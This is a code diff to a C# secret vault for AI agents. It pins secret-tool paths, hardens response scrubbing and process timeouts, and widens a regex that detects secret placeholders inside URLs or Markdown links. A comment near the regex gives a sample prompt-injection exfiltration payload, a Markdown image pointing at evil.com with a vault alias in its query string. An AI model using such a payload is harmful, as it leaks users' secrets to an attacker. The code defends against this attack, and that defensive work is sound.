@@ -36,6 +36,26 @@ public sealed class AgentSecretVault
     private const string LibsecretMarkerPrefix = "LTV2:LIBSECRET:";
     private const string OsKeystoreService = "locktier.agent-vault";
 
+    private static readonly string[] LinuxSecretToolCandidates =
+    [
+        "/usr/bin/secret-tool",
+        "/bin/secret-tool",
+        "/usr/local/bin/secret-tool",
+    ];
+
+    private static string? ResolveLinuxSecretTool()
+    {
+        foreach (var candidate in LinuxSecretToolCandidates)
+        {
+            if (File.Exists(candidate))
+            {
+                return candidate;
+            }
+        }
+
+        return null;
+    }
+
     private static readonly TimeSpan RegexTimeout = TimeSpan.FromMilliseconds(200);
     private static readonly Regex AliasRegex = new(
         @"^[a-z0-9][a-z0-9_-]{1,47}$",
@@ -50,7 +70,7 @@ public sealed class AgentSecretVault
     // K150 (Rehydration Boundary): Detect placeholders embedded inside URLs or Markdown links/images
     // so prompt injection cannot exfiltrate real secrets via ![x](https://evil.com/?k=lt_vault_alias).
     private static readonly Regex UnsafeUrlOrMarkdownPlaceholderRegex = new(
-        @"(?:https?://[^\s""'<>)\]]*|!?\[[^\]]*\]\([^)]*)\blt_vault_[a-z0-9][a-z0-9_-]{1,47}\b[^\s""'<>)\]]*",
+        @"(?:(?:(?:[a-z][a-z0-9+.-]*:)?//|(?:[a-z][a-z0-9+.-]*):[\\/]{1,2})[^\s""'<>)\]]*|!?\[[^\]]*\]\([^)]*)\blt_vault_[a-z0-9][a-z0-9_-]{1,47}\b[^\s""'<>)\]]*",
         RegexOptions.Compiled | RegexOptions.IgnoreCase,
         RegexTimeout);
 
@@ -66,6 +86,10 @@ public sealed class AgentSecretVault
         "tool_use", "server_tool_use", "mcp_tool_use", "function_call", "tool_call",
         "tool_result", "mcp_tool_result", "function_call_output", "computer_call_output",
         "local_shell_call_output",
+        // Standard OpenAI Responses API tool-call / tool-output node types (K150 completeness).
+        "custom_tool_call", "custom_tool_call_output", "apply_patch_call", "apply_patch_call_output",
+        "local_shell_call", "computer_call", "code_interpreter_call", "image_generation_call",
+        "mcp_list_tools", "mcp_approval_request", "mcp_approval_response",
     };
 
     private readonly string _vaultDir;
@@ -465,18 +489,42 @@ public sealed class AgentSecretVault
             return responseText;
         }
 
-        var scrubbed = responseText;
-        foreach (var secret in injectedSecrets)
+        var secrets = injectedSecrets
+            .Where(s => !string.IsNullOrEmpty(s))
+            .Distinct(StringComparer.Ordinal)
+            .ToList();
+        if (secrets.Count == 0)
         {
-            if (string.IsNullOrEmpty(secret) || secret.Length < 6)
-            {
-                continue;
-            }
+            return responseText;
+        }
 
+        const string marker = "[LOCKTIER-VAULT-SCRUBBED]";
+        // The replacement marker must never itself contain an injected secret, otherwise
+        // scrubbing would re-introduce that secret into the output (e.g. secret "LOCKTIER").
+        var replacement = secrets.Any(s => marker.Contains(s, StringComparison.Ordinal))
+            ? string.Empty
+            : marker;
+
+        var scrubbed = responseText;
+        foreach (var secret in secrets)
+        {
             if (scrubbed.Contains(secret, StringComparison.Ordinal))
             {
-                scrubbed = scrubbed.Replace(secret, "[LOCKTIER-VAULT-SCRUBBED]", StringComparison.Ordinal);
+                scrubbed = scrubbed.Replace(secret, replacement, StringComparison.Ordinal);
             }
+        }
+
+        // Replacing/deleting occurrences can join neighboring characters into a new occurrence
+        // (and the marker-substring fallback is empty); repeat removal until none remain.
+        while (true)
+        {
+            var remaining = secrets.FirstOrDefault(s => scrubbed.Contains(s, StringComparison.Ordinal));
+            if (remaining is null)
+            {
+                break;
+            }
+
+            scrubbed = scrubbed.Replace(remaining, string.Empty, StringComparison.Ordinal);
         }
 
         return scrubbed;
@@ -857,8 +905,27 @@ public sealed class AgentSecretVault
             proc.StartInfo.ArgumentList.Add(account);
             proc.StartInfo.ArgumentList.Add("-w");
             proc.Start();
-            var output = proc.StandardOutput.ReadToEnd().Trim();
-            if (!proc.WaitForExit(3000) || proc.ExitCode != 0 || string.IsNullOrEmpty(output))
+            var stdout = proc.StandardOutput.ReadToEndAsync();
+            var stderr = proc.StandardError.ReadToEndAsync();
+            if (!proc.WaitForExit(3000))
+            {
+                try
+                {
+                    if (!proc.HasExited)
+                    {
+                        proc.Kill(entireProcessTree: true);
+                    }
+                }
+                catch (Exception exception) when (exception is InvalidOperationException or System.ComponentModel.Win32Exception)
+                {
+                }
+
+                return null;
+            }
+
+            var output = stdout.GetAwaiter().GetResult().Trim();
+            _ = stderr.GetAwaiter().GetResult();
+            if (proc.ExitCode != 0 || string.IsNullOrEmpty(output))
             {
                 return null;
             }
@@ -876,9 +943,15 @@ public sealed class AgentSecretVault
     {
         try
         {
+            var secretTool = ResolveLinuxSecretTool();
+            if (secretTool is null)
+            {
+                return false;
+            }
+
             var b64 = Convert.ToBase64String(key);
             using var proc = new Process();
-            proc.StartInfo = new ProcessStartInfo("secret-tool")
+            proc.StartInfo = new ProcessStartInfo(secretTool)
             {
                 UseShellExecute = false,
                 RedirectStandardInput = true,
@@ -907,8 +980,14 @@ public sealed class AgentSecretVault
     {
         try
         {
+            var secretTool = ResolveLinuxSecretTool();
+            if (secretTool is null)
+            {
+                return null;
+            }
+
             using var proc = new Process();
-            proc.StartInfo = new ProcessStartInfo("secret-tool")
+            proc.StartInfo = new ProcessStartInfo(secretTool)
             {
                 UseShellExecute = false,
                 RedirectStandardOutput = true,
@@ -921,8 +1000,27 @@ public sealed class AgentSecretVault
             proc.StartInfo.ArgumentList.Add("account");
             proc.StartInfo.ArgumentList.Add(account);
             proc.Start();
-            var output = proc.StandardOutput.ReadToEnd().Trim();
-            if (!proc.WaitForExit(3000) || proc.ExitCode != 0 || string.IsNullOrEmpty(output))
+            var stdout = proc.StandardOutput.ReadToEndAsync();
+            var stderr = proc.StandardError.ReadToEndAsync();
+            if (!proc.WaitForExit(3000))
+            {
+                try
+                {
+                    if (!proc.HasExited)
+                    {
+                        proc.Kill(entireProcessTree: true);
+                    }
+                }
+                catch (Exception exception) when (exception is InvalidOperationException or System.ComponentModel.Win32Exception)
+                {
+                }
+
+                return null;
+            }
+
+            var output = stdout.GetAwaiter().GetResult().Trim();
+            _ = stderr.GetAwaiter().GetResult();
+            if (proc.ExitCode != 0 || string.IsNullOrEmpty(output))
             {
                 return null;
             }
